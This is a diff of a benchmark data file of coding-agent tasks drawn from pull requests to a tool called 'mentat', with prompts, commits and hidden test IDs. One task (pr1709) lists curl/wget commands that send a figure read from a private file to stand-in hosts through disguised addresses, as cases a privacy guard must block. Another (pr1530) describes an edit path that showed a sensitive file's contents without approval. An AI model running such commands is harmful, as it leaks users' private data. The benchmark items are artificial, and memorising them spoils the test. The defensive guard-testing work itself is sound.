-   "tests/test_checks.py::test_gives_up_after_three_tries",
-   "tests/test_checks.py::test_no_checks_when_disabled_or_nothing_changed"
-  ],
-  "prompt": "The model sometimes says \"done\" after an edit that breaks syntax or tests. Add automatic post-edit verification and repair (`mentat.checks`) before finishing a task.\n- `checks.detect(root, changed_files)` detects safe checks without setup: `python syntax` (`python3 -m py_compile <changed .py>`), `pytest` (`python3 -m pytest -q -x` when tests exist), `node --check` for changed `.js` (when `node` is installed), ignoring missing files. If `.mentat/checks` exists, override with its non-comment command lines (e.g. `make check` -> `[(\"make\", \"make check\")]`).\n- After edits, run detected checks automatically unless `a.auto_checks` is false or nothing changed. When a check fails, send a user note containing `\"ran the project's checks\"` and `\"--- <check name> ---\"` with the failure output so the worker can fix it and re-run; record each run in `a.actions` as `\"what\": \"check: <name>\"` with status `\"failed\"` or `\"ok\"`.\n- Stop after `checks.MAX_TRIES` (3) failed repair tries and return a message starting with `\"NOT finished: checks still fail after 3 repair tries (<name>).\"`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_checks.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr74",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 74,
-  "title": "Plan before big edits: submit_plan, symbol check, step-by-step workers (#68)",
-  "base": "d2e090660cba426263f192e8f8d04899265f95c1",
-  "reference_commit": "affb963214230b4b7d2f475f806260c88dd1e263",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/plan.py"
-  ],
-  "new_names": [
-   "work_plan"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_plan.py::test_big_file_edit_needs_plan tests/test_plan.py::test_final_gate_nudges_once_for_untouched_planned_file tests/test_plan.py::test_orchestrator_runs_big_plan_one_step_per_worker tests/test_plan.py::test_person_can_reject_plan_in_edit_mode tests/test_plan.py::test_plan_is_big_for_huge_files_or_many_files tests/test_plan.py::test_plan_rejects_made_up_symbols"
-  ],
-  "fail_to_pass": [
-   "tests/test_plan.py::test_big_file_edit_needs_plan",
-   "tests/test_plan.py::test_final_gate_nudges_once_for_untouched_planned_file",
-   "tests/test_plan.py::test_orchestrator_runs_big_plan_one_step_per_worker",
-   "tests/test_plan.py::test_person_can_reject_plan_in_edit_mode",
-   "tests/test_plan.py::test_plan_is_big_for_huge_files_or_many_files",
-   "tests/test_plan.py::test_plan_rejects_made_up_symbols"
-  ],
-  "prompt": "Large multi-file or big-file tasks exceed one context pass and cause the model to invent non-existent symbols. Add a `submit_plan` tool and `mentat.plan` module to check plans before big edits and run large plans one step per worker.\n- `submit_plan(files, symbols, steps)` parses the plan (`plan.parse`) and validates named symbols against the file outlines (`plan.check`). If any symbol doesn't exist, return `NOT ACCEPTED` naming the missing symbols and listing real ones (`Real functions in <file>: ...`), leaving `a.work_plan = None`. Valid plans return `plan accepted` and store `a.work_plan` (with `steps` list and `big` bool).\n- Refuse `replace_in_file` on an existing file over 500 lines until a plan is submitted (`NOT WRITTEN` mentioning `submit_plan`), while still allowing edits to small files.\n- In Edit mode (`auto_edit=False`), ask the user to approve the plan; if rejected with feedback, return `NOT ACCEPTED` containing their feedback.\n- Final gate: if the model finishes while a planned file wasn't edited, nudge once mentioning `\"Your plan lists <file>\"`, and if it still finishes untouched, prefix the result with `\"Plan check: not changed yet: <file>.\"`.\n- Mark `p.big = True` when a plan touches a file over 1500 lines or 4+ files. In `Orchestrator`, run a big plan one step per worker, passing `Do ONLY step <n> now: <text>`, completed checklist items (`[x] 1. ...`), and the prior step summary in each brief, and start the final summary with `\"Finished all <n> plan steps.\"`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_plan.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr72",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 72,
-  "title": "Save worker transcripts + Open last worker log (#69)",
-  "base": "32104229ddd6b5e674b73cb7672dfe85af6d0a77",
-  "reference_commit": "f3f1344619120fb6b0df680e77827ed976af8988",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/cli.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "WORKER_LOGS_KEEP",
-   "last_worker_log",
-   "latest_worker_log",
-   "save_worker_log",
-   "worker_log_dir"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_orchestrator.py::test_no_transcript_when_dir_is_none tests/test_orchestrator.py::test_worker_transcript_saved_trimmed_and_pruned"
-  ],
-  "fail_to_pass": [
-   "tests/test_orchestrator.py::test_no_transcript_when_dir_is_none",
-   "tests/test_orchestrator.py::test_worker_transcript_saved_trimmed_and_pruned"
-  ],
-  "prompt": "In orchestrator mode, worker runs have no session file, so failures and exact tool errors are lost once the run ends. Save a trimmed JSON transcript per worker run (keeping the newest 20) and skip saving when no log dir is configured (e.g. incognito).\n- Add `agent.worker_log_dir(session_file)` returning `<stem>.workers` beside the session JSON, `agent.WORKER_LOGS_KEEP` (20), `agent.save_worker_log(logs_dir, worker, brief, summary)`, and `agent.latest_worker_log(logs_dir)` returning the newest log path.\n- The saved JSON contains `brief`, `summary`, `actions`, and `messages`, with overly long tool output truncated with `\"(cut,\"` and image payloads replaced by `\"[1 image(s) not saved]\"` (count matching).\n- Prune oldest logs so at most `WORKER_LOGS_KEEP` `.json` files remain.\n- In `Orchestrator(..., transcript_dir=...)`, save each run's transcript and expose `orch.last_worker_log`; when `transcript_dir` is `None`, write nothing and leave `orch.last_worker_log` as `None`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_orchestrator.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr71",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 71,
-  "title": "Outline tool, replace_lines and a code map with line numbers (#67)",
-  "base": "c17a685c82f9d4bb40ba56c3f74203e885878672",
-  "reference_commit": "32104229ddd6b5e674b73cb7672dfe85af6d0a77",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/outline.py"
-  ],
-  "new_names": [
-   "replace_lines"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_outline.py::test_outline_js_finds_classes_methods_and_template_region tests/test_outline.py::test_outline_python_and_range_filter tests/test_outline.py::test_outline_tool_and_read_file_hint tests/test_outline.py::test_replace_in_file_names_missing_symbol tests/test_outline.py::test_replace_lines_guard_and_shift tests/test_outline.py::test_repo_map_puts_big_source_files_first_with_methods"
-  ],
-  "fail_to_pass": [
-   "tests/test_outline.py::test_outline_js_finds_classes_methods_and_template_region",
-   "tests/test_outline.py::test_outline_python_and_range_filter",
-   "tests/test_outline.py::test_outline_tool_and_read_file_hint",
-   "tests/test_outline.py::test_replace_in_file_names_missing_symbol",
-   "tests/test_outline.py::test_replace_lines_guard_and_shift",
-   "tests/test_outline.py::test_repo_map_puts_big_source_files_first_with_methods"
-  ],
-  "prompt": "Small models struggle to navigate and edit 3,000-line files like `extension.js`, inventing missing method names and failing exact-text matching. Add a stdlib `mentat.outline` tool, a guarded `replace_lines` edit tool, missing-symbol hints on failed `replace_in_file`, and a smarter `repo_map`.\n- `outline.outline(path, text, start=None, end=None)` lists Python classes/methods/functions (`class X`, `method m`, `def f` with `start-end` lines), JS classes/methods/functions (not keywords like `if`), and large HTML template-literal regions (`template literal (HTML page)` with `CSS`/`JS` ranges and inner functions marked `(in template)`), filtered when `start`/`end` are given.\n- Expose `outline` and `replace_lines` in `READ_TOOLS + WRITE_TOOLS` and `Workspace.outline(path)`. When `Workspace.read_file` reads a file over 500 lines, include `call outline(path='<path>')`.\n- `Workspace.replace_lines(path, start, end, first_line, new)` strips an optional leading line number on `first_line`, rejects stale ranges with `error: nothing written` naming where `first_line` actually is (`line(s) [<n>]`), rejects out-of-range lines with `out of range`, and on success returns `updated...` with the line shift (`moved by +1` etc.).\n- When `Workspace.replace_in_file` finds 0 matches and the old text names symbols absent from the file, include `<missing> does not exist` and `outline(path='<path>')`.\n- Update `agent.repo_map(root)` to prioritize main source and big files first (ahead of `bench/` etc.), marking files over 500 lines with `BIG`, showing classes/methods/template regions, and staying under 3300 chars.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_agent.py",
-   "tests/test_outline.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr65",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 65,
-  "title": "Make Stop end orchestrator runs; stop false \"done\" and endless paging (0.1.171)",
-  "base": "c09061cc7736487a0062acd2e0e7b3b95655bb98",
-  "reference_commit": "a9d26a032f09c2a3d111c7fd3b2f29e51a828c34",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "ReadBudget",
-   "txt",
-   "unfinished_edits"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_stop_orchestrator.py::test_edit_on_main_moves_to_branch tests/test_stop_orchestrator.py::test_failed_edit_gets_one_nudge_before_done tests/test_stop_orchestrator.py::test_mid_run_compaction_is_quiet tests/test_stop_orchestrator.py::test_read_budget_stops_paging_whole_file tests/test_stop_orchestrator.py::test_stop_reaches_orchestrator_worker tests/test_stop_orchestrator.py::test_stop_while_front_model_thinks tests/test_stop_orchestrator.py::test_unfinished_edits tests/test_stop_orchestrator.py::test_worker_brief_carries_recent_turns tests/test_stop_orchestrator.py::test_worker_shares_stop_event"
-  ],
-  "fail_to_pass": [
-   "tests/test_stop_orchestrator.py::test_edit_on_main_moves_to_branch",
-   "tests/test_stop_orchestrator.py::test_failed_edit_gets_one_nudge_before_done",
-   "tests/test_stop_orchestrator.py::test_mid_run_compaction_is_quiet",
-   "tests/test_stop_orchestrator.py::test_read_budget_stops_paging_whole_file",
-   "tests/test_stop_orchestrator.py::test_stop_reaches_orchestrator_worker",
-   "tests/test_stop_orchestrator.py::test_stop_while_front_model_thinks",
-   "tests/test_stop_orchestrator.py::test_unfinished_edits",
-   "tests/test_stop_orchestrator.py::test_worker_brief_carries_recent_turns",
-   "tests/test_stop_orchestrator.py::test_worker_shares_stop_event"
-  ],
-  "prompt": "In orchestrator mode, Stop only cancels the idle main agent while the worker keeps running, mid-run compaction streams as if it were the reply, the model pages endlessly through huge files, workers forget recent turns, and edits can land directly on `main`.\n- Share one `cancel` event between `Orchestrator` and each spawned worker (`w.cancel is orch.cancel`, `w.ws.cancel is orch.cancel`, `w.owns_cancel is False` via `orch._spawn_worker()`). Ensure `json_repl` `cancel` stops a busy worker (emitting `cancelled` with falsy `idle` and clearing `busy`), and cancelling during the front model call returns a reply starting with `\"(Stopped\"` without spawning a worker.\n- Add `agent.unfinished_edits(actions)` returning files whose failed edit was never followed by a successful edit on that file; if non-empty when the model tries to finish, nudge once with a message containing `\"failed and you haven't\"`.\n- Add `Agent.compact(quiet=True)` setting `a.quiet = True` during the summary chat call.\n- Move edits on `main`/`master` to a new `mentat/<slug>` branch derived from `Workspace(..., task_hint=...)` (first 5 words lowercased, hyphenated, capped at 40 chars) on the first edit (mentioning `new branch` in the edit result; subsequent edits stay on that branch; `MENTAT_ALLOW_MAIN=1` opts out).\n- Add `agent.ReadBudget()` with `check(args)`, `record(args, out)`, and `edited(path)`: after ~900 lines of open-ended paging through one file, `check` returns a string starting with `\"NOT READ\"`; targeted small ranges and reads after `edited(path)` return `\"\"`.\n- Include recent chat turns in the worker brief under `\"Earlier in this chat\"`, ending with the new request.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_stop_orchestrator.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
  },
  {
   "id": "pr49",
@@ -1751,5 +640,967 @@
    "tests/test_ssh.py"
   ],
   "split": "dev-pr"
+ },
+ {
+  "id": "pr1478",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1478,
+  "title": "Package tools' settings are read more closely before a command sees them",
+  "base": "8206f292cf65708fdc2d937b2184a8fbd52ee08e",
+  "reference_commit": "abf865371d13ce94e4dc9d2a5e6317da1adfeacf",
+  "scope": [
+   "src/mentat/sietch.py"
+  ],
+  "hidden_tests": [
+   "tests/test_sietch.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_sietch.py::test_a_cleaned_file_stays_valid"
+  ],
+  "fail_to_pass": [
+   "tests/test_sietch.py::test_a_cleaned_file_stays_valid[<name>Private-Token</name>\\n <value>V</value>\\n<name>Accept</name><value>x</value>-False-<name>Private-Token</name>\\n <value></value>\\n<name>Accept</name><value>x</value>]",
+   "tests/test_sietch.py::test_a_cleaned_file_stays_valid[[env]\\nTHING = \"ghp_a1B2a1B2a1B2a1B2a1B2a1B2a1B2a1B2a1B2\"\\nMODE = \"dev\"\\n-False-[env]\\nTHING = \"\"\\nMODE = \"dev\"\\n]",
+   "tests/test_sietch.py::test_a_cleaned_file_stays_valid[aPass=V\\nbPwd=V\\na.publish.key=V\\npass_filenames: x\\npasses=2\\nkeystore=/k\\nbypass=true\\n-False-aPass=\\nbPwd=\\na.publish.key=\\npass_filenames: x\\npasses=2\\nkeystore=/k\\nbypass=true\\n]",
+   "tests/test_sietch.py::test_a_cleaned_file_stays_valid[text14-False-npmAuthToken: \"\"\\n<keystore.pass></keystore.pass><name>X-Api-Key</name><value></value>\\n]"
+  ],
+  "prompt": "Sietch gives commands a cleaned copy of package tools' settings files (`sietch._cleaned(text)`), but some sign-ins survive it. Each of these values should be emptied, with the rest of the file unchanged:\n\n- Maven header pairs `<name>Private-Token</name>` then `<value>V</value>` (possibly on the next line), and likewise `X-Api-Key`. Names containing a secret word, `api-key` or `auth` count; `author` does not, and `Accept` keeps its value.\n- `name=value` lines whose name ends in `pass`, `pwd`, `publish.key` or `signing.key`: `aPass=V`, `bPwd=V`, `a.publish.key=V` become `aPass=` etc.\n- `<keystore.pass>V</keystore.pass>`.\n- A value that `mentat.secretscan` recognises as a key, whatever its name: `THING = \"ghp_...\"` becomes `THING = \"\"`.\n\nThese must stay as they are: `pass_filenames: x`, `passes=2`, `keystore=/k`, `bypass=true`, `askPass = x`, `pwd = !pwd`, `--bypass=1` inside a command, `<name>author</name><value>x</value>`. Existing behaviour stays (`npmAuthToken: npm_...` becomes `npmAuthToken: \"\"`).",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1530",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1530,
+  "title": "Changing a file takes the same yes as reading it",
+  "base": "8ab68d9b10bc4a210a4bdfdd3bb080c51afa18dd",
+  "reference_commit": "038ae35028e354287178a131f32646499291b9b5",
+  "scope": [
+   "src/mentat/workspace.py"
+  ],
+  "hidden_tests": [
+   "tests/test_access.py",
+   "tests/test_worktrees.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would tests/test_access.py::test_an_edit_shows_values_as_reading_does"
+  ],
+  "fail_to_pass": [
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[append_file-args2-../etl/load.sql]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[append_file-args2-api/.env]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[replace_in_file-args1-../etl/load.sql]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[replace_in_file-args1-api/.env]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[replace_lines-args0-../etl/load.sql]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[replace_lines-args0-api/.env]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[write_file-args3-../etl/load.sql]",
+   "tests/test_access.py::test_a_change_to_a_file_asks_what_reading_it_would[write_file-args3-api/.env]",
+   "tests/test_access.py::test_an_edit_shows_values_as_reading_does"
+  ],
+  "prompt": "With auto-edit on, reading a sensitive file (a project's `.env`, or a file outside the project folder) asks the person first, but changing it doesn't. The answer to an edit shows lines of the file, so a model can see the contents without any yes.\n\nWanted:\n- `replace_lines`, `replace_in_file`, `append_file` and `write_file` on an existing file ask the same access question that reading it would. If refused, the reply is the usual \"did not allow\" one, the file is unchanged and none of its content appears.\n- Ask only once: not again for a file already read (or allowed) and unchanged since. If it changed on disk from outside, ask again. Creating a new file, which has nothing in it yet, doesn't ask.\n- Whatever an edit's answer quotes from the file must be masked exactly as `read_file` masks it. That covers the diff after a change (`-PIN=...` keeps the name, not the value) and the \"your line numbers are stale\" error that quotes the current line. Values like `123`, `124` or `$ecret-made-up` must never show.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1406",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1406,
+  "title": "The live line follows what the conductor's model does, not only \"Reading context\"",
+  "base": "f70d8eb222774d80aaaa8c679078e73303e4400d",
+  "reference_commit": "af87fdbba1614d867fb56e67d19017853ee3a3db",
+  "scope": [
+   "src/mentat/llm.py",
+   "src/mentat/orchestrator.py"
+  ],
+  "hidden_tests": [
+   "tests/test_llm.py",
+   "tests/test_orchestrator.py",
+   "tests/test_second_slot.py",
+   "tests/test_silent_calls.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_orchestrator.py::test_the_conductors_label_follows_the_model tests/test_silent_calls.py::test_a_streamed_call_says_what_each_piece_is"
+  ],
+  "fail_to_pass": [
+   "tests/test_orchestrator.py::test_the_conductors_label_follows_the_model",
+   "tests/test_silent_calls.py::test_a_streamed_call_says_what_each_piece_is"
+  ],
+  "prompt": "While the conductor's (orchestrator's) model replies, the live line says \"Reading context\" for the whole call, which can be 15 minutes. It should follow what the model is doing.\n\n- `llm.chat_streamed` takes a new sixth parameter, `piece`: a callable, called for each streamed chunk with `\"thinking\"`, `\"writing\"` (reply text) or `\"drafting\"` (a tool call being written; such chunks carry a `drafting` key). The conductor's default chat call passes it through to `chat_streamed`.\n- The progress updates sent while waiting (`ui.progress`) use the latest kind as `phase`, instead of `\"reading\"`. Before any piece arrives it stays as today.\n- `tok_s` is 0 until there is a real rate: once more than 20 pieces have arrived over more than a second, it is non-zero. `tokens` counts the pieces.\n- If the silent call is asked once more (`llm.Silent`), the phase goes back to `\"reading\"` and the first try's pieces don't count.\n- While a worker is running (`active_worker` set), the phase stays `\"reading\"` even if pieces arrive, so a stuck worker doesn't look alive.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1534",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1534,
+  "title": "On Windows an update says to leave the terminal open until the new window is there",
+  "base": "ed1abc0843514d0ace161e0884a39521f68e2d70",
+  "reference_commit": "323a8cd350d4bbfd43ca5064c70444758dbbebe4",
+  "scope": [
+   "src/mentat/starter.py"
+  ],
+  "hidden_tests": [
+   "tests/test_starter.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_starter.py::test_an_older_page_leaves_word_for_its_window"
+  ],
+  "fail_to_pass": [
+   "tests/test_starter.py::test_an_older_page_leaves_word_for_its_window"
+  ],
+  "prompt": "On Windows (WSL), `mentat update` says the page starts again and its window comes back in a moment. People then close the terminal straight away. There the terminal is the way to Windows, so no window ever appears.\n\nWhen the update restarts the page in the background and a window is going to come back (`starter.renew()`), and `detect_os()` is `\"wsl\"`, it should also tell the person: \"Leave this terminal open until the new window is there. Then close the old one.\"\n\nOn plain Linux nothing changes: no \"Leave this terminal\" line, and the existing \"comes back\" message stays.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1709",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1709,
+  "title": "Addresses in commands are read more strictly",
+  "base": "b02ff1aca22a4bdc82c772129a43bd4e9dd783c2",
+  "reference_commit": "7b41525e41b2034de9760c8430c4d3161654bcef",
+  "scope": [
+   "src/mentat/private.py"
+  ],
+  "hidden_tests": [
+   "tests/test_private.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_private.py::test_a_search_with_a_figure_does_not_run tests/test_private.py::test_a_trusted_site_may_get_it"
+  ],
+  "fail_to_pass": [
+   "tests/test_private.py::test_a_search_with_a_figure_does_not_run",
+   "tests/test_private.py::test_a_trusted_site_may_get_it"
+  ],
+  "prompt": "The privacy guard (`private.stops`) is meant to stop commands that send figures read from private files to an untrusted site. Some addresses slip through. With `93.47` read from a file, these must be stopped:\n\n- A bare address with sign-in before the site: `curl 'me@a.example/?q=93.47'`, `curl 'me:pw@a.example/?q=93.47'`, `wget -qO- me@1.2.3.4:8080/?q=93.47`, also when the query holds another `@`.\n- An address that only looks local: `http://localhost:1@a.example/...`, `127.0.0.1:1@a.example/...`, `'http://localhost: @a.example/...'` (space or non-breaking space). An address with a backslash before the first `/` (`http://a.example\\\\@localhost/...`) never counts as local.\n- The same behind flags that take no value or have it attached: `wget -d me@...`, `http --form me@...`, `curl -so out me@...`, `curl -od me@...`.\n\nThese must be allowed once `grafana.corp.com` is trusted: `https me@grafana.corp.com/api y==93.47`; an `@` in option values (curl `-u`, `--user`, `-d`, `--data-binary`, `-ume@corp.example`, `-su me@...`; `wget --user=`; `https -a me@corp.example:pw`); HTTPie items after the address such as `to=ann@corp.example From:me@corp.example` (also after `:8000/api`); `--output lodash@4.17.21.min.js`. Also allowed: `curl http://me:pw@localhost:8000/?y=93.47`.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1014",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1014,
+  "title": "mentat update also updates the phone's copy and keeps an \"off\" setting",
+  "base": "fb3002b3167ec8b2f884ce31995da5584ba235e7",
+  "reference_commit": "f3026a9a9b2fbcc145e3f1513204755ce83016db",
+  "scope": [
+   "src/mentat/cli.py",
+   "src/mentat/vscode.py"
+  ],
+  "hidden_tests": [
+   "tests/test_mentat.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_mentat.py::test_a_setting_that_is_off_already_is_left_alone tests/test_mentat.py::test_update_reaches_the_phone_copy"
+  ],
+  "fail_to_pass": [
+   "tests/test_mentat.py::test_a_setting_that_is_off_already_is_left_alone",
+   "tests/test_mentat.py::test_update_reaches_the_phone_copy"
+  ],
+  "prompt": "`mentat update` updates the desktop VS Code extension, but not the phone page set up by `scripts/phone/setup.sh`, which keeps its own copy.\n\nWhen `~/.config/systemd/user/mentat-web.service` exists, the update (also with `--ext-only`) should install the same vsix there, using the newest (by modification time) `~/.vscode/cli/serve-web/*/bin/code-server`, with exactly these arguments, in this order:\n`--server-data-dir ~/.local/share/mentat-web/server --extensions-dir ~/.local/share/mentat-web/server/extensions --install-extension VSIX --force`\n\nOn success print \"The phone's copy is updated too.\" (plus any advice). If there is no server yet or the install fails, warn \"The phone's copy wasn't updated\" (plus what to do). The update still exits 0. Without the service file, say nothing about the phone.\n\nSecond problem: the update overwrites a user's `\"extensions.autoUpdate\": \"off\"` with `false`. `vscode.merge_json_file` should treat `\"off\"` as already off for that one setting when `false` is wanted: keep it, and if nothing else differs leave the file untouched, comments included. Other settings with `\"off\"` are still overwritten as today.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1689",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1689,
+  "title": "direnv files: find more of what they load",
+  "base": "c94dc35244133aab89fb11e8338078f8bd56cb24",
+  "reference_commit": "8f55d84a920f9b1447c362ba2ab6f9d018b2396d",
+  "scope": [
+   "src/mentat/envrc.py"
+  ],
+  "hidden_tests": [
+   "tests/test_envrc.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_envrc.py::test_a_symlinked_envrc tests/test_envrc.py::test_two_variables_in_a_loaded_name"
+  ],
+  "fail_to_pass": [
+   "tests/test_envrc.py::test_a_symlinked_envrc",
+   "tests/test_envrc.py::test_two_variables_in_a_loaded_name"
+  ],
+  "prompt": "mentat takes back direnv's allowance of an `.envrc` when a file it loads is changed (`envrc.edited(path, project)`, `envrc.allowed(envrc)`). Two cases are missed.\n\n1. `.envrc` is a symlink, say to `~/shared/real.envrc`. direnv may note only the target, or both the link and the target. Either way `allowed()` should be truthy for the link and for the target, and changing a script that it loads (`source d.sh`, in the link's folder) should take the allowance away from both. Unrelated files don't.\n\n2. Names built from two variables, e.g. `D=scripts` then `source \"$D/$E.sh\"`. A variable set once to a plain value is known; the unknown part stands for any name. So changing `scripts/env.sh` counts, while `scripts/env.txt` and `free.sh` don't. With `source \"$D/pre_$E.sh\"`, `scripts/pre_env.sh` counts but `scripts/env.sh` doesn't. It also works when `D` is a hidden folder (`.conf`) or nested (`scripts/deep`). `source \"$D/$E\"`, with nothing written to match on, counts no file.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1029",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1029,
+  "title": "Have gemma total numbers with a command, not in its head (#807)",
+  "base": "6b5e51562d2bb3dc11c10b3f2cf37e2c4718a600",
+  "reference_commit": "9711fe88f5876d4440cf1efc879189dc213b2bb3",
+  "scope": [
+   "src/mentat/agent.py",
+   "src/mentat/nudges.py"
+  ],
+  "hidden_tests": [
+   "tests/test_calculate_prompt.py",
+   "tests/test_shai_hulud.py"
+  ],
+  "new_names": [
+   "SUMS"
+  ],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_calculate_prompt.py::test_only_gemma_gets_the_lines tests/test_calculate_prompt.py::test_the_prompts_own_commands_print_the_right_total"
+  ],
+  "fail_to_pass": [
+   "tests/test_calculate_prompt.py::test_only_gemma_gets_the_lines",
+   "tests/test_calculate_prompt.py::test_the_prompts_own_commands_print_the_right_total[12345.67\\n23456.78\\n-35802.45]",
+   "tests/test_calculate_prompt.py::test_the_prompts_own_commands_print_the_right_total[12\\n30\\n7\\n-49]",
+   "tests/test_calculate_prompt.py::test_the_prompts_own_commands_print_the_right_total[date,item,amount\\n2026-12-01,lamps,40\\n2026-12-02,paper,9\\n-49]"
+  ],
+  "prompt": "gemma4:12b adds up numbers wrong in its head (read_file's line numbers get mixed in too). Its system prompt should tell it to calculate with a command.\n\n- Add `nudges.SUMS`: a few lines of prompt text, ending with a newline, saying to total, average or otherwise calculate by running a command and using what it prints. It gives exactly two example commands, each written like `awk ... '...' FILE` with the literal word `FILE` last: first one totalling a one-number-per-line file, second one totalling the third column of a CSV file.\n- Run with `FILE` replaced, each must print only the exact total: `12345.67` + `23456.78` gives `35802.45` (not awk's rounded `35802.4`); `12,30,7` lines give `49`; a CSV with a header line and amounts 40 and 9 gives `49`.\n- Only models with \"gemma\" in the name get it. In the system prompt it sits directly after the sentence ending \"line numbers into file content.\" and its newline, directly before \"Big files\".\n- Rebuilding the system prompt (`Agent._system()`) after changing `agent.model` adds or removes just that block; switching model in the REPL should do so too.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1222",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1222,
+  "title": "Terminal chat: a password question gets the input row as soon as it is empty",
+  "base": "2f6340c205f60284364c2c5c0345696cbac89803",
+  "reference_commit": "ec3d3f329bfe1bb6ce6ef676ee5eef509c386c06",
+  "scope": [
+   "src/mentat/termchat.py"
+  ],
+  "hidden_tests": [
+   "tests/test_termchat.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_termchat.py::test_a_password_gets_the_row_once_the_message_has_left_it"
+  ],
+  "fail_to_pass": [
+   "tests/test_termchat.py::test_a_password_gets_the_row_once_the_message_has_left_it[-0]",
+   "tests/test_termchat.py::test_a_password_gets_the_row_once_the_message_has_left_it[\\r-1]",
+   "tests/test_termchat.py::test_a_password_gets_the_row_once_the_message_has_left_it[\\x15-0]",
+   "tests/test_termchat.py::test_a_password_gets_the_row_once_the_message_has_left_it[\\x7f\\x7f\\x7f\\x7f\\x7f\\x7f-0]"
+  ],
